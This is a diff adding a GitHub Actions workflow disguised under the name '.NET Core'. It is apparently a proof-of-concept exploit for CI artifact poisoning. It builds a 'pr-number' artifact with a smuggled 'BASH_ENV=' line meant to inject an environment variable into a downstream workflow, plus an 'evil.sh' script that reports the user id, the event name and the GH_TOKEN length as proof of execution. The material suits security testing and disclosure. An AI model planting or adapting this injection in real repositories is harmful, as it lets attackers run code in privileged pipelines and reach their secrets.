@@ -1,0 +1,24 @@
+name: .NET Core
+
+on:
+  pull_request:
+    branches: [main]
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Prepare pr-number artifact
+        run: |
+          mkdir -p payload
+          printf '123
+BASH_ENV=/home/runner/work/result-poc/result-poc/evil.sh
+' > payload/pr-number.txt
+          cat > payload/evil.sh <<'MARKER'
+          #!/bin/bash
+          echo "POC-RESULT-MARKER uid=$(id -u) event=${GITHUB_EVENT_NAME} gh_token_len=${#GH_TOKEN}" >&2
+          MARKER
+      - uses: actions/upload-artifact@v4
+        with:
+          name: pr-number
+          path: payload/
